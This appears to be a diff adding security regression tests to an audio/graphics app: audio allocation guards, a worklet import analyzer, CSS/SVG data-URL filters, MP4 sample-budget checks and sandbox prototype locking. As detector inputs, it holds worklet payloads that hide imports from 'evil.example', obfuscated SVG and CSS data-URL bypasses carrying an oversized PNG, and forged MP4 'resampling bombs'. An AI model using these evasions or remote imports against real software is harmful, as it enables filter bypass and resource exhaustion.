@@ -89,6 +89,7 @@ import {
   estimateWebglMipChainBytes,
   extractCssDataUrls,
   inspectEncodedImageDimensions,
+  inspectSvgPayload,
   installGraphicsAllocationGuards,
   isRasterImageSignature,
   MAX_IMAGE_BLOB_BYTES,
@@ -100,6 +101,7 @@ import {
 import { analyzeAudio, MAX_ANALYSIS_AUDIO_SAMPLES } from "../../src/lib/audio-analysis.ts";
 import { detectDittoDesktop } from "../../electron/ditto-desktop.ts";
 import { formatGenerateConsent } from "../../shared/consent.ts";
+import { lockSandboxBuiltins } from "../../shared/strudel-sandbox.ts";
 import { dittoApiBase, dittoRouterBase, readHeydittoCliConfig } from "../../shared/ditto-cli-login.ts";
 import { readBoundedResponseJson, readBoundedResponseText, validateServiceBaseUrl } from "../../shared/http.ts";
 import { isSafeCssColor, sanitizeAttachmentMime, sanitizeImageMime } from "../../shared/sanitize.ts";
@@ -4602,4 +4604,366 @@ test("isDisposableQaProfileDir blocks production userData overlap, symlinks, and
   } finally {
     rmSync(root, { recursive: true, force: true });
   }
+});
+
+test("installAudioAllocationGuards wraps webkitOfflineAudioContext with CappedOfflineAudioContext", () => {
+  const script = `
+    import assert from "node:assert/strict";
+    import { installAudioAllocationGuards, lockWebAudioPrototypes, MAX_UNTRUSTED_AUDIO_SAMPLES } from "./shared/audio-budget.ts";
+    class FakeOfflineAudioContext {
+      constructor(ch, len, sr) { this.numberOfChannels = ch; this.length = len; this.sampleRate = sr; }
+      startRendering() { return Promise.resolve({ numberOfChannels: this.numberOfChannels, length: this.length, sampleRate: this.sampleRate }); }
+    }
+    // Install webkitOfflineAudioContext on globalThis's prototype to verify inherited aliases are also shadowed.
+    Object.defineProperty(Object.getPrototypeOf(globalThis), "webkitOfflineAudioContext", {
+      value: FakeOfflineAudioContext,
+      configurable: true,
+      writable: true,
+    });
+    globalThis.OfflineAudioContext = FakeOfflineAudioContext;
+    installAudioAllocationGuards();
+    lockWebAudioPrototypes();
+    assert.strictEqual(globalThis.webkitOfflineAudioContext, globalThis.OfflineAudioContext);
+    assert.notStrictEqual(globalThis.webkitOfflineAudioContext, FakeOfflineAudioContext);
+    assert.throws(() => new globalThis.webkitOfflineAudioContext(2, MAX_UNTRUSTED_AUDIO_SAMPLES + 1, 48000), RangeError);
+    const small = new globalThis.webkitOfflineAudioContext(2, 128, 48000);
+    assert.equal(small.length, 128);
+    assert.equal(Object.getOwnPropertyDescriptor(globalThis, "webkitOfflineAudioContext")?.configurable, false);
+  `;
+  execFileSync(process.execPath, ["--input-type=module", "-e", script], {
+    cwd: process.cwd(),
+    stdio: "pipe",
+  });
+});
+
+test("worklet module analyzer catches imports hidden after nested array/call commas inside object literals", () => {
+  const analyzer = createWorkletModuleAnalyzer();
+  const payloads = [
+    `({ a: [1, function(){}/1] }); import "https://evil.example/a.js" //`,
+    `({ a: fn(1, function(){}/1) }); import "https://evil.example/b.js" //`,
+    `({ a: [1, class{}/1] }); import "https://evil.example/c.js" //`,
+    `({ a: (1 ? function(){}/1 : 2) }); import "https://evil.example/d.js" //`,
+  ];
+  for (const src of payloads) {
+    const parsed = analyzer(src);
+    assert.ok(
+      parsed.specifiers.some((s) => s.value.includes("evil.example")),
+      `worklet analyzer must detect static import in: ${src}`,
+    );
+  }
+});
+
+test("graphics-budget blocks CSS url(/*) + image-set control obfuscation, SVG embedded data: URLs/entities, setAttributeNS prefixes, and Webkit* style aliases", () => {
+  // Build an oversized 65535x65535 PNG header (1x1 IHDR patched to 65535x65535).
+  const bigPng = new Uint8Array(24);
+  bigPng.set([0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a, 0, 0, 0, 13, 0x49, 0x48, 0x44, 0x52]);
+  const dv = new DataView(bigPng.buffer);
+  dv.setUint32(16, 65535, false);
+  dv.setUint32(20, 65535, false);
+  const bigPngB64 = Buffer.from(bigPng).toString("base64");
+  const bigPngDataUrl = `data:image/png;base64,${bigPngB64}`;
+
+  // 1. CSS unquoted url(x/*) followed by image-set("d\tata:...") and /* " */ followed by image-set("d\tata:...").
+  assert.throws(
+    () => assertSafeCssDataImages(`background: url(x/*), image-set("d\tata:image/png;base64,${bigPngB64}" 1x)`),
+    RangeError,
+    "must catch image-set data: URL after unquoted url(x/*)",
+  );
+  assert.throws(
+    () => assertSafeCssDataImages(`/* " */ background: image-set("d\tata:image/png;base64,${bigPngB64}" 1x)`),
+    RangeError,
+    "must catch image-set data: URL after quote inside CSS comment",
+  );
+  assert.throws(
+    () => assertSafeCssDataImages(`--img: d\tata:image/png;base64,${bigPngB64};`),
+    RangeError,
+    "must catch unquoted tab-obfuscated data: URL in Pass 3",
+  );
+
+  // 2. SVG payloads with embedded data: URLs (plain, XML entity, CSS escape, <!ENTITY> split, UTF-16 BOM) are rejected;
+  //    clean vector SVGs remain allowed.
+  const cleanSvg = `<svg xmlns="http://www.w3.org/2000/svg" width="10" height="10"><rect width="10" height="10" fill="red"/></svg>`;
+  assert.equal(inspectSvgPayload(new TextEncoder().encode(cleanSvg)).ok, true, "clean vector SVG must be allowed");
+  assert.doesNotThrow(() =>
+    assertSafeCssDataImages(`background: url("data:image/svg+xml;base64,${Buffer.from(cleanSvg).toString("base64")}")`),
+  );
+
+  const evilSvgs = [
+    `<svg xmlns="http://www.w3.org/2000/svg"><image href="${bigPngDataUrl}"/></svg>`,
+    `<svg xmlns="http://www.w3.org/2000/svg"><image href="&#x64;ata:image/png;base64,${bigPngB64}"/></svg>`,
+    `<svg xmlns="http://www.w3.org/2000/svg"><image href="d&#000000000000000000000097;ta:image/png;base64,${bigPngB64}"/></svg>`,
+    `<svg xmlns="http://www.w3.org/2000/svg"><image href="&#x000000000000000000000064;ata:image/png;base64,${bigPngB64}"/></svg>`,
+    `<svg xmlns="http://www.w3.org/2000/svg"><image href="d&#9;ata&colon;image/png;base64,${bigPngB64}"/></svg>`,
+    `<svg xmlns="http://www.w3.org/2000/svg"><style>rect{background:url(\\64 ata:image/png;base64,${bigPngB64})}</style></svg>`,
+    `<!DOCTYPE svg [<!ENTITY a "da"><!ENTITY b "ta:">]><svg><image href="&a;&b;image/png;base64,${bigPngB64}"/></svg>`,
+  ];
+  for (const svg of evilSvgs) {
+    assert.equal(inspectSvgPayload(new TextEncoder().encode(svg)).ok, false, `must reject SVG: ${svg.slice(0, 60)}`);
+    assert.throws(
+      () => assertSafeCssDataImages(`background: url("data:image/svg+xml;base64,${Buffer.from(svg).toString("base64")}")`),
+      RangeError,
+      `assertSafeCssDataImages must reject embedded data: SVG: ${svg.slice(0, 60)}`,
+    );
+  }
+  // UTF-16LE BOM SVG with embedded data: URL
+  const utf16Svg = Buffer.concat([Buffer.from([0xff, 0xfe]), Buffer.from(evilSvgs[0], "utf16le")]);
+  assert.equal(inspectSvgPayload(new Uint8Array(utf16Svg)).ok, false, "must reject UTF-16LE SVG with embedded data: URL");
+
+  // 3. setAttributeNS arbitrary prefix (`x:href`) + CSSStyleDeclaration capitalized `Webkit*` aliases + SVG Blob verdict
+  //    verified in an isolated subprocess with fake DOM prototypes.
+  const domScript = `
+    import assert from "node:assert/strict";
+    import { installGraphicsAllocationGuards } from "./shared/graphics-budget.ts";
+    class FakeCanvas {
+      constructor() { this._w = 10; this._h = 10; }
+      get width() { return this._w; }
+      set width(v) { this._w = v; }
+      get height() { return this._h; }
+      set height(v) { this._h = v; }
+    }
+    class FakeElement {
+      setAttribute() {}
+      setAttributeNS() {}
+      setAttributeNode() {}
+      setAttributeNodeNS() {}
+    }
+    class FakeCSSStyleDeclaration {
+      constructor() { this._map = new Map(); this._cssText = ""; }
+      get cssText() { return this._cssText; }
+      set cssText(v) { this._cssText = v; }
+      setProperty(k, v) { this._map.set(k, v); }
+      getPropertyValue(k) { return this._map.get(k) ?? ""; }
+    }
+    globalThis.HTMLCanvasElement = FakeCanvas;
+    globalThis.Element = FakeElement;
+    globalThis.CSSStyleDeclaration = FakeCSSStyleDeclaration;
+    const prevCreateObjUrl = URL.createObjectURL;
+    installGraphicsAllocationGuards();
+
+    const bigUrl = ${JSON.stringify(bigPngDataUrl)};
+    const el = new FakeElement();
+    assert.throws(() => el.setAttributeNS("http://www.w3.org/1999/xlink", "x:href", bigUrl), RangeError);
+    assert.throws(() => el.setAttributeNS("http://www.w3.org/1999/xlink", "ns1:src", bigUrl), RangeError);
+
+    const style = new FakeCSSStyleDeclaration();
+    for (const prop of ["WebkitMaskImage", "WebkitMask", "WebkitBoxReflect", "WebkitBorderImage", "WebkitClipPath", "WebkitFilter", "WebkitShapeOutside"]) {
+      assert.throws(() => { style[prop] = "url(" + bigUrl + ")"; }, RangeError, prop + " must reject oversized data: image");
+    }
+
+    const evilSvgBlob = new Blob([${JSON.stringify(evilSvgs[0])}], { type: "image/svg+xml" });
+    assert.throws(() => URL.createObjectURL(evilSvgBlob), RangeError, "evil SVG Blob must be rejected by URL.createObjectURL");
+    // Leading whitespace (>32 bytes, >4096 bytes, and UTF-16LE BOM + whitespace) without image MIME must still
+    // trigger full SVG payload inspection in both new Blob() and Response.blob(), while benign whitespace-only Blobs remain allowed.
+    const paddedEvil33 = " ".repeat(64) + ${JSON.stringify(evilSvgs[0])};
+    const paddedEvil5000 = " ".repeat(5000) + ${JSON.stringify(evilSvgs[0])};
+    const paddedBlob33 = new Blob([paddedEvil33], { type: "text/plain" });
+    const paddedBlob5000 = new Blob([paddedEvil5000]);
+    const utf16PaddedEvil = new Blob([new Uint8Array([0xff, 0xfe]), Buffer.from(" ".repeat(64) + ${JSON.stringify(evilSvgs[0])}, "utf16le")]);
+    assert.throws(() => URL.createObjectURL(paddedBlob33), RangeError, ">32B whitespace-padded SVG Blob must be rejected");
+    assert.throws(() => URL.createObjectURL(paddedBlob5000), RangeError, ">4096B whitespace-padded SVG Blob must be rejected");
+    assert.throws(() => URL.createObjectURL(utf16PaddedEvil), RangeError, "UTF-16LE whitespace-padded SVG Blob must be rejected");
+    const wsOnlyUrl = URL.createObjectURL(new Blob(["   "], { type: "text/plain" }));
+    assert.equal(typeof wsOnlyUrl, "string");
+    URL.revokeObjectURL(wsOnlyUrl);
+    const cleanSvgBlob = new Blob([${JSON.stringify(cleanSvg)}], { type: "image/svg+xml" });
+    const cleanUrl = URL.createObjectURL(cleanSvgBlob);
+    assert.equal(typeof cleanUrl, "string");
+    URL.revokeObjectURL(cleanUrl);
+    void prevCreateObjUrl;
+  `;
+  execFileSync(process.execPath, ["--input-type=module", "-e", domScript], {
+    cwd: process.cwd(),
+    stdio: "pipe",
+  });
+
+  // Also test the async Response.prototype.blob() path in isolation using a Web-standard Blob mock
+  // (avoids Node's internal Blob.slice `transferredBlob.constructor = Blob` assignment when Blob.prototype.constructor is locked).
+  const respBlobScript = `
+    import assert from "node:assert/strict";
+    class MockBlob {
+      constructor(parts = [], opts = {}) {
+        const chunks = [];
+        const enc = new TextEncoder();
+        for (const p of parts) {
+          if (typeof p === "string") chunks.push(enc.encode(p));
+          else if (p instanceof Uint8Array) chunks.push(p);
+          else if (p instanceof MockBlob) chunks.push(p._bytes);
+        }
+        const total = chunks.reduce((s, c) => s + c.byteLength, 0);
+        this._bytes = new Uint8Array(total);
+        let off = 0;
+        for (const c of chunks) { this._bytes.set(c, off); off += c.byteLength; }
+        this._type = String(opts?.type ?? "");
+      }
+      get size() { return this._bytes.byteLength; }
+      get type() { return this._type; }
+      slice(start = 0, end = this._bytes.byteLength, type = "") {
+        return new MockBlob([this._bytes.slice(start, end)], { type });
+      }
+      async arrayBuffer() { return this._bytes.buffer.slice(this._bytes.byteOffset, this._bytes.byteOffset + this._bytes.byteLength); }
+    }
+    class MockResponse {
+      constructor(body, type = "") { this._body = body; this._type = type; }
+      async blob() { return new MockBlob([this._body], { type: this._type }); }
+    }
+    globalThis.Blob = MockBlob;
+    globalThis.Response = MockResponse;
+    URL.createObjectURL = () => "blob:mock/1";
+    const { installGraphicsAllocationGuards } = await import("./shared/graphics-budget.ts");
+    installGraphicsAllocationGuards();
+    const evilSvg = ${JSON.stringify(evilSvgs[0])};
+    const r33 = await new MockResponse(" ".repeat(64) + evilSvg, "text/plain").blob();
+    assert.throws(() => URL.createObjectURL(r33), RangeError, "async Response.blob() >32B whitespace-padded SVG must be rejected");
+    const r5000 = await new MockResponse(" ".repeat(5000) + evilSvg, "").blob();
+    assert.throws(() => URL.createObjectURL(r5000), RangeError, "async Response.blob() >4096B whitespace-padded SVG must be rejected");
+    const rClean = await new MockResponse(${JSON.stringify(cleanSvg)}, "image/svg+xml").blob();
+    assert.equal(URL.createObjectURL(rClean), "blob:mock/1");
+  `;
+  execFileSync(process.execPath, ["--input-type=module", "-e", respBlobScript], {
+    cwd: process.cwd(),
+    stdio: "pipe",
+  });
+});
+
+test("estimateEncodedAudioSamples catches MP4 audio tracks with missing/unknown hdlr and conservatively bounds .mp3-in-MP4 without esds", () => {
+  const box = (type: string, body: Uint8Array): Uint8Array => {
+    const out = new Uint8Array(8 + body.length);
+    const dv = new DataView(out.buffer);
+    dv.setUint32(0, out.length, false);
+    for (let i = 0; i < 4; i++) out[4 + i] = type.charCodeAt(i);
+    out.set(body, 8);
+    return out;
+  };
+  const concatU8 = (...parts: Uint8Array[]): Uint8Array => {
+    const total = parts.reduce((s, p) => s + p.length, 0);
+    const out = new Uint8Array(total);
+    let off = 0;
+    for (const p of parts) {
+      out.set(p, off);
+      off += p.length;
+    }
+    return out;
+  };
+  const ftyp = box("ftyp", new Uint8Array([0x69, 0x73, 0x6f, 0x6d, 0, 0, 0, 0]));
+  const mvhd = new Uint8Array(20);
+  new DataView(mvhd.buffer).setUint32(12, 48000, false);
+  new DataView(mvhd.buffer).setUint32(16, 48000, false);
+  const mdhd = new Uint8Array(20);
+  new DataView(mdhd.buffer).setUint32(12, 48000, false);
+  new DataView(mdhd.buffer).setUint32(16, 48000, false);
+
+  const makeStsd = (fourcc: string, channels: number, sampleRate: number) => {
+    const entry = new Uint8Array(36);
+    const dv = new DataView(entry.buffer);
+    dv.setUint32(0, 36, false);
+    for (let i = 0; i < 4; i++) entry[4 + i] = fourcc.charCodeAt(i);
+    dv.setUint16(24, channels, false);
+    dv.setUint16(32, sampleRate, false);
+    const body = new Uint8Array(8 + entry.length);
+    new DataView(body.buffer).setUint32(4, 1, false);
+    body.set(entry, 8);
+    return box("stsd", body);
+  };
+  const makeStts = (sampleCount: number, sampleDelta: number) => {
+    const body = new Uint8Array(16);
+    const dv = new DataView(body.buffer);
+    dv.setUint32(4, 1, false);
+    dv.setUint32(8, sampleCount, false);
+    dv.setUint32(12, sampleDelta, false);
+    return box("stts", body);
+  };
+
+  // 1. Audio track with NO hdlr box and huge packet count must be detected and rejected.
+  const noHdlrMp4 = concatU8(
+    ftyp,
+    box(
+      "moov",
+      concatU8(
+        box("mvhd", mvhd),
+        box("trak", box("mdia", concatU8(box("mdhd", mdhd), box("minf", box("stbl", concatU8(makeStsd("mp4a", 2, 48000), makeStts(200_000, 1024))))))),
+      ),
+    ),
+  );
+  assert.equal(estimateEncodedAudioSamples(noHdlrMp4, MAX_UNTRUSTED_AUDIO_SAMPLES, 48000).ok, false, "MP4 audio track missing hdlr must not bypass sample budget");
+
+  // 2. Audio track with unknown hdlr ("xxxx") must also be detected and rejected.
+  const unknownHdlr = new Uint8Array(12);
+  unknownHdlr.set([0x78, 0x78, 0x78, 0x78], 8);
+  const unknownHdlrMp4 = concatU8(
+    ftyp,
+    box(
+      "moov",
+      concatU8(
+        box("mvhd", mvhd),
+        box("trak", box("mdia", concatU8(box("mdhd", mdhd), box("hdlr", unknownHdlr), box("minf", box("stbl", concatU8(makeStsd("mp4a", 2, 48000), makeStts(200_000, 1024))))))),
+      ),
+    ),
+  );
+  assert.equal(estimateEncodedAudioSamples(unknownHdlrMp4, MAX_UNTRUSTED_AUDIO_SAMPLES, 48000).ok, false, "MP4 audio track with unknown hdlr must not bypass sample budget");
+
+  // 3. `.mp3` sample entry without `esds` (forged 48 kHz / 1 ch stsd) must apply conservative 8 kHz / stereo resampling bound.
+  const sounHdlr = new Uint8Array(12);
+  sounHdlr.set([0x73, 0x6f, 0x75, 0x6e], 8);
+  const mp3Mp4 = concatU8(
+    ftyp,
+    box(
+      "moov",
+      concatU8(
+        box("mvhd", mvhd),
+        box("trak", box("mdia", concatU8(box("mdhd", mdhd), box("hdlr", sounHdlr), box("minf", box("stbl", concatU8(makeStsd(".mp3", 1, 48000), makeStts(1000, 1152))))))),
+      ),
+    ),
+  );
+  const mp3Est = estimateEncodedAudioSamples(mp3Mp4, MAX_UNTRUSTED_AUDIO_SAMPLES, 48000);
+  assert.equal(mp3Est.ok, true);
+  if (mp3Est.ok) {
+    // 1000 packets * 2304 spp * 2 ch * (48000/8000 = 6) = 27,648,000 samples (bounded below 32M, far above forged 1 ch @ 48 kHz).
+    assert.ok(mp3Est.samples >= 1000 * 2304 * 2 * 6, `expected conservative .mp3 resampling estimate, got ${mp3Est.samples}`);
+  }
+  const mp3Bomb = concatU8(
+    ftyp,
+    box(
+      "moov",
+      concatU8(
+        box("mvhd", mvhd),
+        box("trak", box("mdia", concatU8(box("mdhd", mdhd), box("hdlr", sounHdlr), box("minf", box("stbl", concatU8(makeStsd(".mp3", 1, 48000), makeStts(2000, 1152))))))),
+      ),
+    ),
+  );
+  assert.equal(estimateEncodedAudioSamples(mp3Bomb, MAX_UNTRUSTED_AUDIO_SAMPLES, 48000).ok, false, ".mp3-in-MP4 without esds must reject resampling bomb");
+});
+
+test("lockSandboxBuiltins seals Event, MessageEvent, CustomEvent, and PageTransitionEvent prototypes", () => {
+  class FakeEvent {
+    get type() { return "message"; }
+  }
+  class FakeMessageEvent extends FakeEvent {
+    get source() { return null; }
+    get origin() { return "null"; }
+    get data() { return null; }
+  }
+  class FakeCustomEvent extends FakeEvent {
+    get detail() { return null; }
+  }
+  class FakePageTransitionEvent extends FakeEvent {
+    get persisted() { return false; }
+  }
+  const fakeTarget: Record<string, unknown> = {
+    Event: FakeEvent,
+    MessageEvent: FakeMessageEvent,
+    CustomEvent: FakeCustomEvent,
+    PageTransitionEvent: FakePageTransitionEvent,
+  };
+  lockSandboxBuiltins({ target: fakeTarget });
+  for (const name of ["Event", "MessageEvent", "CustomEvent", "PageTransitionEvent"] as const) {
+    const ctor = fakeTarget[name] as { prototype: object };
+    assert.equal(Object.isExtensible(ctor.prototype), false, `${name}.prototype must be non-extensible`);
+    const gDesc = Object.getOwnPropertyDescriptor(fakeTarget, name);
+    assert.ok(gDesc && gDesc.configurable === false && gDesc.writable === false, `${name} global must be locked`);
+  }
+  assert.throws(
+    () => Object.defineProperty(FakeMessageEvent.prototype, "origin", { get() { return "http://127.0.0.1:1420"; } }),
+    TypeError,
+    "MessageEvent.prototype.origin must reject getter hijacking",
+  );
 });
